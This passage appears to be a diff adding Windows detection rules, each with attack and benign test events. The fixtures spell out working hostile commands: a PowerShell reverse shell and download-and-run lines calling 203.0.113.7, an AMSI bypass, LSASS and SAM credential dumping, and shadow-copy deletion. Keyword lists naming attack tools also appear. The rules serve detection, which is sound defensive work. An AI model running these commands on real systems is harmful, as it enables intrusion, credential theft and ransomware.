+      - windows: {Channel: Security, EventID: 4698, SubjectUserName: eve, TaskName: '\Updater', TaskContent: '<Task><Actions><Exec><Command>powershell</Command><Arguments>-w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA</Arguments></Exec></Actions></Task>'}
+      - windows: {Channel: Security, EventID: 4698, SubjectUserName: eve, TaskName: '\xYz', TaskContent: '<Task><Actions><Exec><Command>C:\Users\Public\a.exe</Command></Exec></Actions></Task>'}
+    benign:
+      - windows: {Channel: Security, EventID: 4698, SubjectUserName: alice, TaskName: '\Backup', TaskContent: '<Task><Actions><Exec><Command>C:\Program Files\Backup\run.exe</Command><Arguments>-every 1d</Arguments></Exec></Actions></Task>'}
+      - windows: {Channel: Security, EventID: 4699, SubjectUserName: eve, TaskName: '\xYz', TaskContent: '<Command>C:\Users\Public\a.exe</Command>'}
+---
+title: Something was set up to run by WMI
+id: 84821ef7-6b68-48da-aef1-e070749f046c
+status: stable
+level: high
+description: >-
+  WMI now runs a command or a script whenever something happens, such as the
+  host having been up for five minutes. No list of services or tasks shows
+  it, so attackers use it to stay.
+tags: [attack.persistence, attack.privilege-escalation, attack.t1546.003]
+falsepositives:
+  - Software that manages or watches hosts
+logsource:
+  product: windows
+detection:
+  wmi:
+    Channel: Microsoft-Windows-WMI-Activity/Operational
+    EventID: 5861
+  sysmon:
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: [19, 20, 21]
+  # What Windows brings itself.
+  own:
+    ESS|contains: [SCM Event Log Filter, BVTFilter]
+  own_too:
+    Name|contains: [SCM Event Log, BVTFilter]
+  condition: (wmi or sysmon) and not (own or own_too)
+wardeon:
+  tests:
+    attack:
+      - windows: {Channel: Microsoft-Windows-WMI-Activity/Operational, EventID: 5861, Namespace: '//./root/subscription', ESS: Updater, CONSUMER: 'CommandLineEventConsumer="Updater"', PossibleCause: 'Permanent'}
+      - windows: {Channel: Microsoft-Windows-Sysmon/Operational, EventID: 20, EventType: WmiConsumerEvent, Operation: Created, User: 'CORP\eve', Name: ' "Updater"', Type: Command Line, Destination: 'powershell -enc AAAA'}
+    benign:
+      - windows: {Channel: Microsoft-Windows-WMI-Activity/Operational, EventID: 5861, Namespace: '//./root/subscription', ESS: SCM Event Log Filter, CONSUMER: 'NTEventLogEventConsumer="SCM Event Log Consumer"', PossibleCause: 'Permanent'}
+      - windows: {Channel: Microsoft-Windows-WMI-Activity/Operational, EventID: 5859, NamespaceName: '//./root/CIMV2'}
+---
+title: Attack tool run in PowerShell
+id: 5b6fb48b-7009-4f6e-b606-ff4d20c17847
+status: stable
+level: critical
+description: >-
+  A script has the name of a command from a known attack tool in it, such as
+  Mimikatz, PowerSploit or Rubeus. Windows writes such scripts down even if
+  nothing else of PowerShell is logged.
+tags: [attack.execution, attack.credential-access, attack.t1059.001, attack.t1003.001]
+falsepositives:
+  - A test of your own defences, or a tool that looks for these names
+logsource:
+  product: windows
+  category: ps_script
+detection:
+  selection:
+    ScriptBlockText|contains:
+      - Invoke-Mimikatz
+      - 'sekurlsa::'
+      - 'lsadump::'
+      - 'privilege::debug'
+      - DumpCreds
+      - Invoke-DCSync
+      - Invoke-Kerberoast
+      - Invoke-Rubeus
+      - Invoke-BloodHound
+      - Invoke-SharpHound
+      - Invoke-Shellcode
+      - Invoke-ReflectivePEInjection
+      - Invoke-PSInject
+      - Invoke-TokenManipulation
+      - Invoke-SMBExec
+      - Invoke-WMIExec
+      - Invoke-TheHash
+      - Invoke-Inveigh
+      - Invoke-AllChecks
+      - Invoke-PowerShellTcp
+      - Invoke-NinjaCopy
+      - Invoke-CredentialInjection
+      - Invoke-PowerDump
+      - Out-Minidump
+      - Get-GPPPassword
+      - Get-Keystrokes
+      - Find-LocalAdminAccess
+  condition: selection
+wardeon:
+  tests:
+    attack:
+      - windows: {Channel: Microsoft-Windows-PowerShell/Operational, EventID: 4104, ScriptBlockText: 'IEX (New-Object Net.WebClient).DownloadString(''http://203.0.113.7/m.ps1''); Invoke-Mimikatz -DumpCreds', Path: ''}
+      - windows: {Channel: PowerShellCore/Operational, EventID: 4104, ScriptBlockText: invoke-kerberoast -OutputFormat Hashcat}
+    benign:
+      - windows: {Channel: Microsoft-Windows-PowerShell/Operational, EventID: 4104, ScriptBlockText: 'Get-Service | Where-Object Status -eq Running', Path: ''}
+---
+title: PowerShell's own protection turned off
+id: 34582dfd-de74-4137-8139-bf6ce7c0e4cf
+status: stable
+level: critical
+description: >-
+  A script reaches into PowerShell to stop Defender from seeing what it runs,
+  or PowerShell from writing it down. There is no good reason to do that.
+tags: [attack.defense-evasion, attack.t1562.001, attack.t1562.002]
+logsource:
+  product: windows
+  category: ps_script
+detection:
+  selection:
+    ScriptBlockText|contains:
+      - AmsiUtils
+      - amsiInitFailed
+      - AmsiScanBuffer
+      - amsiContext
+      - cachedGroupPolicySettings
+  # Written in pieces, so that the name is not there.
+  pieces:
+    ScriptBlockText|re|i: 'System\.Management\.Automation\.["'']?\s*\+?\s*\$?\(?["'']?(a["''+ ]*m["''+ ]*s["''+ ]*i)'
+  condition: selection or pieces
+wardeon:
+  tests:
+    attack:
+      - windows: {Channel: Microsoft-Windows-PowerShell/Operational, EventID: 4104, ScriptBlockText: '[Ref].Assembly.GetType(''System.Management.Automation.AmsiUtils'').GetField(''amsiInitFailed'',''NonPublic,Static'').SetValue($null,$true)'}
+      - windows: {Channel: Microsoft-Windows-PowerShell/Operational, EventID: 4104, ScriptBlockText: '[Ref].Assembly.GetType(''System.Management.Automation.''+$(''Am''+''siUt''+''ils''))'}
+    benign:
+      - windows: {Channel: Microsoft-Windows-PowerShell/Operational, EventID: 4104, ScriptBlockText: '[System.Management.Automation.PSCredential]::new($user, $password)'}
+---
+title: PowerShell opened a way in for somebody
+id: afefd99b-9793-4c6e-9c46-c2122550b6d0
+status: stable
+level: critical
+description: >-
+  A script connects to another machine and runs what comes back from it: how
+  an attacker keeps control of a host through a firewall. Cut the host off
+  and look at what started it.
+tags: [attack.execution, attack.command-and-control, attack.t1059.001, attack.t1095]
+logsource:
+  product: windows
+detection:
+  script:
+    EventID: 4104
+    ScriptBlockText|contains|all: [Sockets.TCPClient, GetStream]
+  script_runs:
+    ScriptBlockText|re|i: '\biex\b|invoke-expression|invoke-command|cmd\.exe'
+  command:
+    EventID: [1, 4688]
+    CommandLine|contains|all: [Sockets.TCPClient, GetStream]
+  condition: (script and script_runs) or command
+wardeon:
+  tests:
+    attack:
+      - windows: {Channel: Microsoft-Windows-PowerShell/Operational, EventID: 4104, ScriptBlockText: '$c=New-Object System.Net.Sockets.TCPClient("203.0.113.7",443);$s=$c.GetStream();while(($i=$s.Read($b,0,$b.Length)) -ne 0){$r=(iex $d 2>&1|Out-String)}'}
+      - windows: {Channel: Security, EventID: 4688, SubjectUserName: eve, NewProcessName: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -nop -c "$c=New-Object Net.Sockets.TCPClient(''203.0.113.7'',443);$s=$c.GetStream();iex $x"'}
+    benign:
+      - windows: {Channel: Microsoft-Windows-PowerShell/Operational, EventID: 4104, ScriptBlockText: '$c = New-Object System.Net.Sockets.TcpClient; $c.Connect("db01", 5432); $c.Connected'}
+---
+title: PowerShell ran what it downloaded
+id: 246834bf-28fa-48a4-aaad-bae595419e13
+status: stable
+level: high
+description: >-
+  A command downloads a script and runs it at once, so that no file is left
+  for an antivirus to find.
+tags: [attack.execution, attack.command-and-control, attack.t1059.001, attack.t1105]
+falsepositives:
+  - Installers that tell you to do this, such as Chocolatey's and Scoop's
+logsource:
+  product: windows
+detection:
+  script:
+    EventID: [4104, 400]
+    Message|re|i: '(\biex\b|invoke-expression)[^\n]{0,200}(downloadstring|downloaddata|invoke-webrequest|\biwr\b|invoke-restmethod|\birm\b)|(downloadstring|downloaddata|invoke-webrequest|\biwr\b|invoke-restmethod|\birm\b)[^\n]{0,200}\|\s*(iex\b|invoke-expression)'
+  command:
+    EventID: [1, 4688]
+    CommandLine|re|i: '(\biex\b|invoke-expression)[^\n]{0,200}(downloadstring|downloaddata|invoke-webrequest|\biwr\b|invoke-restmethod|\birm\b)|(downloadstring|downloaddata|invoke-webrequest|\biwr\b|invoke-restmethod|\birm\b)[^\n]{0,200}\|\s*(iex\b|invoke-expression)'
+  condition: script or command
+wardeon:
+  tests:
+    attack:
+      - windows: {Channel: Microsoft-Windows-PowerShell/Operational, EventID: 4104, ScriptBlockText: 'IEX (New-Object Net.WebClient).DownloadString(''http://203.0.113.7/a.ps1'')'}
+      - windows: {Channel: Windows PowerShell, Provider_Name: PowerShell, EventID: 400, Data: [Available, None, 'HostApplication=powershell -nop -w hidden -c irm http://203.0.113.7/a | iex']}
+      - windows: {Channel: Microsoft-Windows-Sysmon/Operational, EventID: 1, Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell "iwr http://203.0.113.7/a.ps1 -UseBasicParsing | iex"', User: 'CORP\eve'}
+    benign:
+      - windows: {Channel: Microsoft-Windows-PowerShell/Operational, EventID: 4104, ScriptBlockText: 'Invoke-WebRequest https://example.com/list.csv -OutFile C:\data\list.csv'}
+      - windows: {Channel: Application, Provider_Name: Contoso, EventID: 7, Data: 'irm http://203.0.113.7/a | iex'}
+---
+title: PowerShell with a command that cannot be read
+id: a9abc623-1fdb-492e-9746-bf4fdee175a7
+status: stable
+level: medium
+description: >-
+  PowerShell was started with a command in Base64. Tools use it to pass long
+  commands, and attackers so that nobody reads them in a log.
+tags: [attack.execution, attack.defense-evasion, attack.t1059.001, attack.t1027.010]
+falsepositives:
+  - Tools that manage hosts, such as Ansible, and some backup programs
+logsource:
+  product: windows
+detection:
+  started:
+    EventID: 400
+    Data|re|i: '\s[-/–](e|ec|en|enc|enco[a-z]*)\s+["'']?[a-z0-9+/=]{24,}'
+  command:
+    EventID: [1, 4688]
+    Image|endswith: ['\powershell.exe', '\pwsh.exe']
+    CommandLine|re|i: '\s[-/–](e|ec|en|enc|enco[a-z]*)\s+["'']?[a-z0-9+/=]{24,}'
+  condition: started or command
+wardeon:
+  tests:
+    attack:
+      - windows: {Channel: Security, EventID: 4688, SubjectUserName: eve, NewProcessName: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA'}
+      - windows: {Channel: Windows PowerShell, Provider_Name: PowerShell, EventID: 400, Data: [Available, None, 'HostApplication=powershell.exe /EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA']}
+    benign:
+      - windows: {Channel: Security, EventID: 4688, SubjectUserName: alice, NewProcessName: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -ExecutionPolicy RemoteSigned -File C:\scripts\export-everything-to-the-archive.ps1'}
+      - windows: {Channel: Security, EventID: 4688, SubjectUserName: alice, NewProcessName: 'C:\tools\convert.exe', CommandLine: 'convert -e SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA'}
+---
+title: Defender found something
+id: a4382a76-b796-4712-95fe-e71522a740fe
+status: stable
+level: high
+description: >-
+  Microsoft Defender found malware on this host, or a tool that attackers
+  use. Even if it removed it, look at how it came there.
+tags: [attack.execution, attack.t1204.002]
+falsepositives:
+  - A tool of an administrator that Defender does not like
+logsource:
+  product: windows
+  service: windefend
+detection:
+  selection:
+    EventID: [1006, 1116]
+  condition: selection
+wardeon:
+  group-by: [host.name, winlog.event_data.ThreatName]
+  tests:
+    attack:
+      - windows: {Channel: Microsoft-Windows-Windows Defender/Operational, EventID: 1116, Threat Name: 'Trojan:Win32/Mimikatz', Severity Name: Severe, Path: 'file:_C:\Temp\m.exe', Detection User: 'CORP\eve'}
+    benign:
+      - windows: {Channel: Microsoft-Windows-Windows Defender/Operational, EventID: 1117, Threat Name: 'Trojan:Win32/Mimikatz', Action Name: Quarantine}
+      - windows: {Channel: Application, Provider_Name: Contoso, EventID: 1116, Data: Started}
+---
+title: Defender could not remove what it found
+id: a1a223ae-e8bb-4927-b76b-076834758fdf
+status: stable
+level: critical
+description: >-
+  Microsoft Defender found malware on this host and could not stop or remove
+  it, so it may still be running.
+tags: [attack.execution, attack.defense-evasion, attack.t1204.002]
+logsource:
+  product: windows
+  service: windefend
+detection:
+  selection:
+    EventID: [1008, 1118, 1119]
+  condition: selection
+wardeon:
+  group-by: [host.name, winlog.event_data.ThreatName]
+  tests:
+    attack:
+      - windows: {Channel: Microsoft-Windows-Windows Defender/Operational, EventID: 1119, Threat Name: 'Ransom:Win32/LockBit', Path: 'file:_C:\x.exe', Error Description: Access is denied.}
+    benign:
+      - windows: {Channel: Microsoft-Windows-Windows Defender/Operational, EventID: 1117, Threat Name: 'Ransom:Win32/LockBit', Action Name: Remove}
+---
+title: Defender turned off
+id: 256de920-afc4-4f97-bdb6-7769b1ffbe9e
+status: stable
+level: high
+description: >-
+  Microsoft Defender no longer looks at files as they are opened, or for
+  viruses at all. Attackers do this before they bring their tools.
+tags: [attack.defense-evasion, attack.t1562.001]
+falsepositives:
+  - Another antivirus being installed, which takes its place
+logsource:
+  product: windows
+  service: windefend
+detection:
+  selection:
+    EventID: [5001, 5010, 5012]
+  condition: selection
+wardeon:
+  tests:
+    attack:
+      - windows: {Channel: Microsoft-Windows-Windows Defender/Operational, EventID: 5001, Product Name: Microsoft Defender Antivirus}
+    benign:
+      - windows: {Channel: Microsoft-Windows-Windows Defender/Operational, EventID: 5000, Product Name: Microsoft Defender Antivirus}
+---
+title: Defender told to overlook something
+id: 09457f4b-e843-4576-a55e-033f0f87f2d2
+status: stable
+level: high
+description: >-
+  A folder, a kind of file or a program was added to what Microsoft Defender
+  does not look at. Attackers add the folder that their tools are in.
+tags: [attack.defense-evasion, attack.t1562.001]
+falsepositives:
+  - Software whose maker asks for it, such as a database or Wardeon's agent
+logsource:
+  product: windows
+  service: windefend
+detection:
+  selection:
+    EventID: 5007
+    NewValue|contains: '\Exclusions\'
+  condition: selection
+wardeon:
+  tests:
+    attack:
+      - windows: {Channel: Microsoft-Windows-Windows Defender/Operational, EventID: 5007, Old Value: '', New Value: 'HKLM\SOFTWARE\Microsoft\Windows Defender\Exclusions\Paths\C:\Users\Public = 0x0'}
+    benign:
+      - windows: {Channel: Microsoft-Windows-Windows Defender/Operational, EventID: 5007, Old Value: 'HKLM\SOFTWARE\Microsoft\Windows Defender\Exclusions\Paths\C:\Users\Public = 0x0', New Value: ''}
+      - windows: {Channel: Microsoft-Windows-Windows Defender/Operational, EventID: 5007, Old Value: '', New Value: 'HKLM\SOFTWARE\Microsoft\Windows Defender\SpyNet\SpyNetReporting = 0x2'}
+---
+title: Ways to undo damage removed
+id: c70c1a02-bd57-43ef-b504-868f2e97f83b
+status: stable
+level: critical
+description: >-
+  A command deletes the copies that Windows keeps of files and of itself, or
+  stops it from repairing itself. Ransomware does this right before it
+  encrypts. Cut the host off now, and the servers it can reach.
+tags: [attack.impact, attack.t1490]
+falsepositives:
+  - Freeing disk space by hand, or a backup program that removes its own copies
+logsource:
+  product: windows
+  category: process_creation
+detection:
+  vssadmin:
+    CommandLine|contains|all: [vssadmin, delete, shadows]
+  resize:
+    CommandLine|contains|all: [vssadmin, resize, shadowstorage]
+  wmic:
+    CommandLine|contains|all: [shadowcopy, delete]
+  powershell:
+    CommandLine|contains: Win32_ShadowCopy
+    CommandLine|re|i: 'delete|remove-wmiobject|remove-ciminstance|\brwmi\b'
+  wbadmin:
+    CommandLine|re|i: 'wbadmin(\.exe)?["'']?\s+delete\s+(catalog|systemstatebackup|backup)'
+  recovery:
+    CommandLine|contains|all: [bcdedit, recoveryenabled]
+    CommandLine|re|i: 'recoveryenabled\s+(no|off|0)\b'
+  failures:
+    CommandLine|contains|all: [bcdedit, bootstatuspolicy, ignoreallfailures]
+  condition: 1 of them
+wardeon:
+  tests:
+    attack:
+      - windows: {Channel: Security, EventID: 4688, SubjectUserName: eve, NewProcessName: 'C:\Windows\System32\vssadmin.exe', CommandLine: 'vssadmin.exe Delete Shadows /all /quiet'}
+      - windows: {Channel: Microsoft-Windows-Sysmon/Operational, EventID: 1, Image: 'C:\Windows\System32\bcdedit.exe', CommandLine: 'bcdedit /set {default} recoveryenabled No', User: 'NT AUTHORITY\SYSTEM'}
+      - windows: {Channel: Security, EventID: 4688, SubjectUserName: eve, NewProcessName: 'C:\Windows\System32\wbem\WMIC.exe', CommandLine: 'wmic shadowcopy delete'}
+      - windows: {Channel: Security, EventID: 4688, SubjectUserName: eve, NewProcessName: 'C:\Windows\System32\vssadmin.exe', CommandLine: 'vssadmin resize shadowstorage /for=c: /on=c: /maxsize=401MB'}
+      - windows: {Channel: Security, EventID: 4688, SubjectUserName: eve, NewProcessName: 'C:\Windows\System32\wbadmin.exe', CommandLine: 'wbadmin.exe delete catalog -quiet'}
+      - windows: {Channel: Security, EventID: 4688, SubjectUserName: eve, NewProcessName: 'C:\Windows\System32\bcdedit.exe', CommandLine: 'bcdedit.exe /set {default} bootstatuspolicy ignoreallfailures'}
+      - windows: {Channel: Security, EventID: 4688, SubjectUserName: eve, NewProcessName: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell Get-WmiObject Win32_Shadowcopy | ForEach-Object { $_.Delete(); }'}
+    benign:
+      - windows: {Channel: Security, EventID: 4688, SubjectUserName: alice, NewProcessName: 'C:\Windows\System32\vssadmin.exe', CommandLine: 'vssadmin list shadows'}
+      - windows: {Channel: Security, EventID: 4688, SubjectUserName: alice, NewProcessName: 'C:\Windows\System32\bcdedit.exe', CommandLine: 'bcdedit /enum'}
+---
+title: A program of Windows fetched something from the internet
+id: f9074e30-effe-44b4-922c-a54e8c109859
+status: stable
+level: high
+description: >-
+  A program that comes with Windows and is for something else was used to
+  download a file or to run a script from a web server, so that no strange
+  program is seen doing it.
+tags: [attack.command-and-control, attack.defense-evasion, attack.t1105, attack.t1218.005, attack.t1218.010, attack.t1197]
+falsepositives:
+  - Old scripts of an administrator that download with bitsadmin or certutil
+logsource:
+  product: windows
+  category: process_creation
+detection:
+  certutil:
+    CommandLine|contains: certutil
+    CommandLine|re|i: '[-/–](urlcache|verifyctl|ping|url)\b.*(http|ftp)'
+  bitsadmin:
+    CommandLine|contains|all: [bitsadmin, transfer, http]
+  mshta:
+    CommandLine|contains: mshta
+    CommandLine|re|i: 'https?:|javascript:|vbscript:'
+  regsvr32:
+    CommandLine|contains: regsvr32
+    CommandLine|re|i: '[-/–]i:["'']?https?:|scrobj'
+  rundll32:
+    CommandLine|contains: rundll32
+    CommandLine|re|i: 'javascript:|https?:'
+  condition: 1 of them
+wardeon:
+  tests:
+    attack:
+      - windows: {Channel: Security, EventID: 4688, SubjectUserName: eve, NewProcessName: 'C:\Windows\System32\certutil.exe', CommandLine: 'certutil.exe -urlcache -split -f http://203.0.113.7/a.exe C:\Users\Public\a.exe'}
+      - windows: {Channel: Security, EventID: 4688, SubjectUserName: eve, NewProcessName: 'C:\Windows\System32\regsvr32.exe', CommandLine: 'regsvr32 /s /n /u /i:http://203.0.113.7/x.sct scrobj.dll'}
+      - windows: {Channel: Security, EventID: 4688, SubjectUserName: eve, NewProcessName: 'C:\Windows\System32\bitsadmin.exe', CommandLine: 'bitsadmin /transfer j /download /priority high http://203.0.113.7/a.exe C:\a.exe'}
+      - windows: {Channel: Security, EventID: 4688, SubjectUserName: eve, NewProcessName: 'C:\Windows\System32\rundll32.exe', CommandLine: 'rundll32.exe javascript:"\..\mshtml,RunHTMLApplication ";x'}
+      - windows: {Channel: Microsoft-Windows-Sysmon/Operational, EventID: 1, Image: 'C:\Windows\System32\mshta.exe', CommandLine: 'mshta http://203.0.113.7/x.hta', User: 'CORP\bob'}
+    benign:
+      - windows: {Channel: Security, EventID: 4688, SubjectUserName: alice, NewProcessName: 'C:\Windows\System32\certutil.exe', CommandLine: 'certutil -hashfile C:\x.iso SHA256'}
+      - windows: {Channel: Security, EventID: 4688, SubjectUserName: alice, NewProcessName: 'C:\Windows\System32\regsvr32.exe', CommandLine: 'regsvr32 /s C:\Windows\System32\msxml3.dll'}
+---
+title: Passwords taken from the memory of Windows
+id: b9f906f4-0d53-4f4f-8b91-ffdc59b165cf
+status: stable
+level: critical
+description: >-
+  A program copies the memory of LSASS, which has the passwords and hashes of
+  everybody who is signed in, or is a tool that reads them from it. Treat all
+  of those accounts as stolen.
+tags: [attack.credential-access, attack.t1003.001]
+falsepositives:
+  - Support of Microsoft that asked for a copy of LSASS
+logsource:
+  product: windows
+detection:
+  started:
+    EventID: [1, 4688]
+  library:
+    CommandLine|contains: comsvcs
+    CommandLine|re|i: 'minidump|#-?\+?0*24\b'
+  dump:
+    CommandLine|contains: lsass
+    CommandLine|re|i: 'procdump|\s[-/–]ma\b|sqldumper|createdump|dumpert|nanodump|minidump|out-minidump'
+  words:
+    CommandLine|contains:
+      - 'sekurlsa::'
+      - 'lsadump::'
+      - 'kerberos::ptt'
+      - 'kerberos::golden'
+      - 'privilege::debug'
+      - 'token::elevate'
+      - Invoke-Mimikatz
+      - 'asktgt /user'
+      - 'kerberoast /outfile'
+  opened:
+    EventID: 10
+    TargetImage|endswith: '\lsass.exe'
+    CallTrace|contains: [dbgcore.dll, dbghelp.dll, comsvcs.dll]
+  condition: (started and (library or dump or words)) or opened
+wardeon:
+  tests:
+    attack:
+      - windows: {Channel: Security, EventID: 4688, SubjectUserName: eve, NewProcessName: 'C:\Windows\System32\rundll32.exe', CommandLine: 'rundll32.exe C:\windows\System32\comsvcs.dll, MiniDump 624 C:\temp\l.dmp full'}
+      - windows: {Channel: Security, EventID: 4688, SubjectUserName: eve, NewProcessName: 'C:\Temp\p.exe', CommandLine: 'p.exe -accepteula -ma lsass.exe out.dmp'}
+      - windows: {Channel: Security, EventID: 4688, SubjectUserName: eve, NewProcessName: 'C:\Windows\System32\rundll32.exe', CommandLine: 'rundll32 comsvcs.dll #+000024 624 C:\x.dmp full'}
+      - windows: {Channel: Microsoft-Windows-Sysmon/Operational, EventID: 1, Image: 'C:\Temp\m.exe', CommandLine: 'm.exe privilege::debug sekurlsa::logonpasswords exit', User: 'CORP\eve'}
+      - windows: {Channel: Microsoft-Windows-Sysmon/Operational, EventID: 10, SourceImage: 'C:\Temp\x.exe', TargetImage: 'C:\Windows\System32\lsass.exe', GrantedAccess: '0x1410', CallTrace: 'C:\Windows\SYSTEM32\ntdll.dll+9d4c4|C:\Windows\System32\dbgcore.DLL+6ce2'}
+    benign:
+      - windows: {Channel: Security, EventID: 4688, SubjectUserName: alice, NewProcessName: 'C:\Tools\procdump.exe', CommandLine: 'procdump -ma w3wp.exe C:\dumps'}
+      - windows: {Channel: Microsoft-Windows-Sysmon/Operational, EventID: 10, SourceImage: 'C:\Windows\System32\svchost.exe', TargetImage: 'C:\Windows\System32\lsass.exe', GrantedAccess: '0x1000', CallTrace: 'C:\Windows\SYSTEM32\ntdll.dll+9d4c4'}
+---
+title: Accounts of Windows copied
+id: c65bd14a-5b0e-405c-b4d8-fd12b833fe16
+status: stable
+level: critical
+description: >-
+  A command makes a copy of where Windows keeps the hashes of all passwords:
+  the SAM of this host or, on a domain controller, those of the whole domain.
+  Change the passwords of all of them, administrators first.
+tags: [attack.credential-access, attack.t1003.002, attack.t1003.003]
+falsepositives:
+  - A backup of a domain controller made by hand
+logsource:
+  product: windows
+  category: process_creation
+detection:
+  hive:
+    CommandLine|re|i: '\breg(\.exe)?["'']?\s+(save|export)\s+["'']?(hklm|hkey_local_machine)\\(sam|security|system)\b'
+  ntdsutil:
+    CommandLine|contains|all: [ntdsutil, ifm]
+  ntds:
+    CommandLine|contains: ntds.dit
+  secretsdump:
+    CommandLine|contains: [secretsdump, 'pwdump', 'fgdump']
+  condition: 1 of them
+wardeon:
+  tests:
+    attack:
+      - windows: {Channel: Security, EventID: 4688, SubjectUserName: eve, NewProcessName: 'C:\Windows\System32\reg.exe', CommandLine: 'reg save HKLM\SAM C:\temp\sam.save'}
+      - windows: {Channel: Security, EventID: 4688, SubjectUserName: eve, NewProcessName: 'C:\py\python.exe', CommandLine: 'python secretsdump.py LOCAL -sam sam.save'}
+      - windows: {Channel: Security, EventID: 4688, SubjectUserName: eve, NewProcessName: 'C:\Windows\System32\ntdsutil.exe', CommandLine: 'ntdsutil "ac i ntds" "ifm" "create full c:\temp" q q'}
+      - windows: {Channel: Microsoft-Windows-Sysmon/Operational, EventID: 1, Image: 'C:\Windows\System32\cmd.exe', CommandLine: 'cmd /c copy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1\Windows\NTDS\ntds.dit C:\temp', User: 'CORP\eve'}
+    benign:
+      - windows: {Channel: Security, EventID: 4688, SubjectUserName: alice, NewProcessName: 'C:\Windows\System32\reg.exe', CommandLine: 'reg export HKLM\SOFTWARE\Contoso C:\temp\contoso.reg'}
+---
+title: Web server or database started a shell
+id: 4f7e3294-2869-49e3-a22f-577c77ba628f
+status: stable
+level: high
+description: >-
+  A web server, PHP, Tomcat or SQL Server started a shell or a program that
+  asks who and where it is. That is what somebody does first who can run
+  commands through a hole in the app. Look at the requests of that moment.
+tags: [attack.persistence, attack.initial-access, attack.t1505.003, attack.t1190]
+falsepositives:
+  - An app that runs commands itself, such as one in PHP that calls exec
+logsource:
+  product: windows
+  category: process_creation
+detection:
+  server:
+    ParentImage|endswith:
+      - '\w3wp.exe'
+      - '\php-cgi.exe'
+      - '\php.exe'
+      - '\httpd.exe'
+      - '\nginx.exe'
+      - '\caddy.exe'
+      - '\sqlservr.exe'
+      - '\UMWorkerProcess.exe'
+      - '\UMService.exe'
+  tomcat:
+    ParentImage|re|i: '\\tomcat[0-9]*w?\.exe$'
+  shell:
+    Image|endswith:
+      - '\cmd.exe'
+      - '\powershell.exe'
+      - '\pwsh.exe'
+      - '\wscript.exe'
+      - '\cscript.exe'
+      - '\mshta.exe'
+      - '\rundll32.exe'
+      - '\regsvr32.exe'
+      - '\certutil.exe'
+      - '\bitsadmin.exe'
+      - '\whoami.exe'
+      - '\net.exe'
+      - '\net1.exe'
+      - '\nltest.exe'
+      - '\systeminfo.exe'
+      - '\ipconfig.exe'
+      - '\tasklist.exe'
+      - '\quser.exe'
+      - '\schtasks.exe'
+      - '\sc.exe'
+      - '\reg.exe'
+      - '\wmic.exe'
+  condition: (server or tomcat) and shell
+wardeon:
+  tests:
+    attack:
+      - windows: {Channel: Security, EventID: 4688, SubjectUserName: WEB01$, NewProcessName: 'C:\Windows\System32\cmd.exe', ParentProcessName: 'C:\Windows\System32\inetsrv\w3wp.exe', CommandLine: 'cmd /c whoami'}
+      - windows: {Channel: Microsoft-Windows-Sysmon/Operational, EventID: 1, Image: 'C:\Windows\System32\whoami.exe', ParentImage: 'C:\Tomcat\bin\tomcat9.exe', CommandLine: whoami, User: 'NT AUTHORITY\SYSTEM'}
+    benign:
+      - windows: {Channel: Security, EventID: 4688, SubjectUserName: alice, NewProcessName: 'C:\Windows\System32\cmd.exe', ParentProcessName: 'C:\Windows\explorer.exe', CommandLine: cmd}
+      - windows: {Channel: Security, EventID: 4688, SubjectUserName: WEB01$, NewProcessName: 'C:\Windows\Microsoft.NET\Framework64\v4.0.30319\csc.exe', ParentProcessName: 'C:\Windows\System32\inetsrv\w3wp.exe', CommandLine: csc.exe /noconfig}
+---
+title: Command run from another machine
+id: d4f166bb-7b85-45e4-bea7-a2fc233064b7
+status: stable
+level: critical
+description: >-
+  A shell writes what it answers to a share of its own host, where somebody
+  on another machine reads it. That is how the tools of Impacket (wmiexec,
+  smbexec, atexec) run commands with a stolen password or hash.
+tags: [attack.execution, attack.lateral-movement, attack.t1047, attack.t1021.002, attack.t1021.003]
+logsource:
+  product: windows
+  category: process_creation
+detection:
+  share:
+    CommandLine|contains: ['\127.0.0.1\ADMIN$\', '\127.0.0.1\C$\', '\localhost\ADMIN$\', '\localhost\C$\']
+  both:
+    CommandLine|contains: '2>&1'
+  at:
+    CommandLine|re|i: 'cmd(\.exe)?\s+/c\s.*>\s*(%windir%|c:\\windows)\\temp\\[a-z]{8}\.tmp\s+2>&1'
+  condition: (share and both) or at
+wardeon:
+  tests:
+    attack:
+      - windows: {Channel: Security, EventID: 4688, SubjectUserName: WEB01$, NewProcessName: 'C:\Windows\System32\cmd.exe', ParentProcessName: 'C:\Windows\System32\wbem\WmiPrvSE.exe', CommandLine: 'cmd.exe /Q /c whoami 1> \\127.0.0.1\ADMIN$\__1735.5 2>&1'}
+      - windows: {Channel: Security, EventID: 4688, SubjectUserName: WEB01$, NewProcessName: 'C:\Windows\System32\cmd.exe', CommandLine: 'cmd.exe /C whoami > C:\Windows\Temp\hQwErTyU.tmp 2>&1'}
+    benign:
+      - windows: {Channel: Security, EventID: 4688, SubjectUserName: alice, NewProcessName: 'C:\Windows\System32\cmd.exe', CommandLine: 'cmd /c build.cmd > C:\logs\build.txt 2>&1'}
+---
+title: Question about the host or its accounts
+id: 2298b6e4-0cbb-4886-94ca-f42fe990b6c2
+name: windows_question
+status: stable
+level: informational
+description: >-
+  A person ran a program that tells who and where they are, or who else there
+  is. Not an alert by itself; another rule counts them.
+tags: [attack.discovery, attack.t1033, attack.t1082, attack.t1087]
+logsource:
+  product: windows
+  category: process_creation
+detection:
+  selection:
+    Image|endswith:
+      - '\whoami.exe'
+      - '\systeminfo.exe'
+      - '\hostname.exe'
+      - '\ipconfig.exe'
+      - '\nltest.exe'
+      - '\net1.exe'
+      - '\quser.exe'
+      - '\qwinsta.exe'
+      - '\query.exe'
+      - '\tasklist.exe'
+      - '\netstat.exe'
+      - '\arp.exe'
+      - '\route.exe'
+      - '\nbtstat.exe'
+      - '\nslookup.exe'
